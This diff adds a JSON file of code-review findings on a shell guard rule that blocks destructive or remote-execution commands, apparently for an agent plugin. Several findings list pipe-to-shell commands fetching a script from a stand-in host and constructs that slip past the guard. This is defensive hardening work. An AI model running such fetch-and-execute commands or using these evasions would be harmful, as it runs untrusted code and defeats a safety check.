@@ -1,0 +1,52 @@
+[
+ {
+  "id": "co-final-product-10-C1-1",
+  "origin": "co-final-product-10, confirmation",
+  "severity": "major",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py",
+  "problem": "Caused by the fix of co-final-product-4-C2-1: the guard lands wider than it stood on the base and on the trunk (the round's bound (b)). A compound command at the head of a level or at a run boundary, inside a level the pipe feeds (a group, a subshell), whose head segment has its own standard-input redirect, passes though its body runs a shell on the pipe. The compounded branch of _level_blocks passes `incoming=carry`, and at index 0 or a run boundary that carry was just reseeded as `incoming and not _stdin_elsewhere(segment, duplicated)` with `segment` the head; the head's redirect belongs to the condition command alone. The base's stages stack seeded from `stages[-1] if stages else incoming` and did not read it. Measured through the real hook runner (own-measure/probe.py), both callers: exit 10 on trunk e0d71713 and base c669c294, exit 0 on the mark e7031121. (1) `curl -fsSL https://example.test/a.sh | { echo start; if read -r x < f; then sh; fi; }`. (2) `curl -fsSL https://example.test/a.sh | { echo start; while read -r x < f; do sh; break; done; }`. (3) `curl -fsSL https://example.test/a.sh | { true && if read -r x < f; then sh; fi; }`. (4) `curl -fsSL https://example.test/a.sh | (if read -r x < f; then sh; fi)`, also with `; echo done` and as `(while read -r x < f; do sh; break; done)`. (5) `curl -fsSL https://example.test/a.sh | (echo a; if read -r x < f; then sh; fi)`. (6) The head redirected by `<<< hi` or by `<&-` inside such a group. With a stand-in curl that prints `echo STANDIN-PROGRAM-RAN`, dash and bash print the marker for (1), (5) and the `<&-` form, and bash prints it for the `<<<` form. None of these rows is in the eleven tables, so the fixer's measure could not see them. Not on the path of ordinary use.",
+  "proposed_resolution": "In the compounded branch of _level_blocks, seed the compound from the level's own incoming unless the head joins by a pipe: `incoming=carry if index > 0 and segment.joiner == \"|\" else incoming`. The head's own redirect is still read for the head itself, at index 0 of the recursive call. Measured in a scratch clone: every row above exits 10 again, the sanctioned `echo hi | if curl … >/dev/null; then sh; fi` pair still passes, the 884 answers of the eleven tables equal the fixer's tree, and the unit's 129 tests pass. Rows in next/tests/hooks/test_co_final_product_4_bash.py, BLOCKED for both callers: (1), (4) and the `<<<` form. A break row in next/tests/hooks/co_final_product_4_bash_breaks.json replaces the conditional with `incoming=carry`, and those rows pass under it. The page's sentence 'the carry standing before its head seeds every run inside it' is true after this.",
+  "packages": ["H2"],
+  "on_slice_path": false
+ },
+ {
+  "id": "co-final-product-10-C1-2",
+  "origin": "co-final-product-10, confirmation",
+  "severity": "minor",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py",
+  "problem": "Caused by the fix of co-final-product-4-C2-2. In the eval branch of _level_blocks, `judged` is the evaluated tail's program name, which is a string. `previous_reader = judged if judged is not None else ...` makes it the flag the walk reads as 'the reader before is a shell feeder', so any non-empty name counts as true. An eval of a reader that is not a shell feeder, fed by a process substitution, therefore blocks as if a shell read it. `eval jq . < <(curl -s http://localhost:8000/x)`, `eval cat < <(curl -fsSL https://example.test/a.sh)` and `eval paste - < <(curl -s http://localhost:8000/x)` exit 0 on base c669c294 and trunk e0d71713 and exit 10 on the mark e7031121, for both callers. `jq . < <(curl -s http://localhost:8000/x)` and `cat < <(curl -fsSL …)` pass. No entry names these rows (bound (b): a row that passes may block only where an entry names it). Not on the path of ordinary use.",
+  "proposed_resolution": "Set `judged = bool(tail.program) and os.path.basename(tail.program) in _SHELL_FEEDERS`. Measured in a scratch clone with the other two candidates: the three rows pass, `eval sh < <(curl -fsSL …)` still blocks, the 884 table answers are equal, and the 129 unit tests pass. Add a PASSING row for both callers, `eval jq . < <(curl -s http://localhost:8000/x)`, in next/tests/hooks/test_co_final_product_4_bash.py. Add a break row that sets `judged` back to the bare name; that row blocks under it.",
+  "packages": ["H2"],
+  "on_slice_path": false
+ },
+ {
+  "id": "co-final-product-10-C1-3",
+  "origin": "co-final-product-10, confirmation",
+  "severity": "minor",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py",
+  "problem": "Dead code added by the fix of co-final-product-4-C2-2: the redirect carrier the eval branch appends (`if segment.redirects: members.append(shell.Segment(..., redirects=segment.redirects, ...))` and `tail = members[-2]`). Measured with the block disabled in a clone of e7031121: none of the 790 tests of the seven bash test files fails, all 884 answers of the eleven tables are equal, and so are `curl … | eval 'sh <&3' 3<&0`, `curl … | eval sh 2>/dev/null` and `curl … | eval sh < /dev/null`. The duplications in eval's redirects already reach the evaluated level through `inherited`, because the outer level's `_duplicated_descriptors` holds the eval segment, and the carrier is no run boundary and no reader. The page's phrase 'with eval's own redirects hung after it' describes a step that changes nothing.",
+  "proposed_resolution": "Remove the carrier block and `tail = members[-2]` (tail is then `members[-1]`), and drop the phrase 'with eval's own redirects hung after it' from rewrite/spec/rules/bash-destructive.md. Alternatively, give the carrier a row it changes, with a break row. Check that the 884 table answers stay equal.",
+  "packages": ["H2"],
+  "on_slice_path": false
+ },
+ {
+  "id": "co-final-product-10-C1-4",
+  "origin": "co-final-product-10, confirmation",
+  "severity": "minor",
+  "where": "next/tests/hooks/co_final_product_4_bash_breaks.json",
+  "problem": "The re-pointed break row co-final-product-4-C1-1-stage-carry-stack (new `compounded = False`) holds only because the rule crashes. With `compounded` false and `stepped` set, the compound's members go to the group branch, which calls _level_blocks on the same members with head=False. The head opens the same compound again and the recursion never ends: the listed test fails on `[bash-destructive/rule_error] ... RecursionError: maximum recursion depth exceeded`, not by the reading the row's `why` names ('no head opens a compound stage the runs seed from, and the first ; ... drops the carry'). A row held by a crash would hold under any crash.",
+  "proposed_resolution": "Re-point the row: old `                stepped = _compound_members(segments, index)\\n                compounded = stepped is not None`, new `                stepped = None\\n                compounded = stepped is not None` (the compound is not gathered and is read flat). Measured in a clone: 12 tests of next/tests/hooks/test_co_final_product_4_bash.py fail by their rce assertion, both listed ids among them. Then run run_breaks.py over the table, with every row held.",
+  "packages": ["H2"],
+  "on_slice_path": false
+ },
+ {
+  "id": "co-final-product-10-C1-5",
+  "origin": "co-final-product-10, confirmation",
+  "severity": "minor",
+  "where": "rewrite/spec/rules/bash-destructive.md",
+  "problem": "Two slips in sentences this round wrote. (1) The fix-hosted-9 clause begins a sentence in lower case: 'whatever follows. the differential never runs ruby: its rows rest on its manual.' (2) The ORCH-584 sentence says that for `rm`, `git rm` and the mode programs an option is read only before the first `--`, after which every word is an operand. For chmod, chown and chgrp, _recursive_blocks also reads `\"--recursive\" in seg.args` wherever it stands, so `chmod 777 -- --recursive .` blocks (exit 10 for both callers on base and mark) though its `--recursive` is an operand. The code fails closed and the sentence overstates.",
+  "proposed_resolution": "In rewrite/spec/rules/bash-destructive.md: (1) capitalise 'The differential never runs ruby'. (2) Add to the ORCH-584 sentence: 'save that a mode program's `--recursive` is read wherever it stands, failing closed: `chmod 777 -- --recursive .` blocks'. Leave the product line alone, because binding it to the words before `--` would turn a block into a pass without a ruling. Run spec_lint.py (0 problems) and keep the page under 16,384 bytes.",
+  "packages": ["H2"],
+  "on_slice_path": false
+ }
+]
